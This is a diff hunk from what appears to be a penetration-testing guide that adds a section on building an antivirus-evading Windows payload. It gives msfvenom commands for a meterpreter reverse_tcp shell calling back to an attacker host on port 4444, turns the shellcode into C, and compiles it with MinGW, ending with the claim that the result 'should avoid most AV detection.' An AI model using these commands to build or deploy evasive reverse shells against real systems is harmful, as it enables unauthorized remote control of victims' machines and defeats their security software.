@@ -89,3 +89,27 @@ Now that our payload has been created and our listener is active, we need to del
 This time we'll use msfvenom to generate our Windows payload using the same host/port as in our previous example. The "-f" flag allows us to specify the format (exe), the "-e" flag lets us specify the specific encoder, and the "-o" flag lets us specify the output to generate (a file called payload.exe)
 
 `msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.1.1.10 LPORT=4444 -f exe -e x86/shikata_ga_nai -o payload.exe`
+
+### Obfuscating the Payload
+
+Generate the shellcode into raw C
+
+`msfvenom -p windows/meterpreter/reverse_tcp LHOST=<IPAddress> LPORT=4444 -f c > shell_code.c 2>&1`
+
+Cat this file and note the "Payload size" value in bytes as well as "unsigned char buf[] =" value
+
+Create a new file to be used (we'll call it payload.txt) and fill with the content from template.metasploit and update the 'unsigned const char payload[] = ""' quotations with the previously noted payload, and the 'size_t size = 0' to the proper payload size in bytes
+
+From a Windows workstation, copy this file down locally
+
+Download and install MinGW in order to compile the code. Once installed, select all of the packages on the "Basic Setup" tab on the left and "Mark for Installation". Next click Installation > Apply Changes > Apply to install these packages.
+
+Edit C:\MinGW\msys\1.0\etc\fstab and verify the line exists "C:\MinGW /mingw"
+
+Open CMD prompt as admin and run the following (assuming we've moved the payload.txt file to C:\temp)
+
+`cd C:\MinGW\bin`
+
+`gcc.exe c:\temp\payload.txt -o c:\temp\payload.exe`
+
+This new payload.exe file can now be used with a handler and should avoid most AV detection.
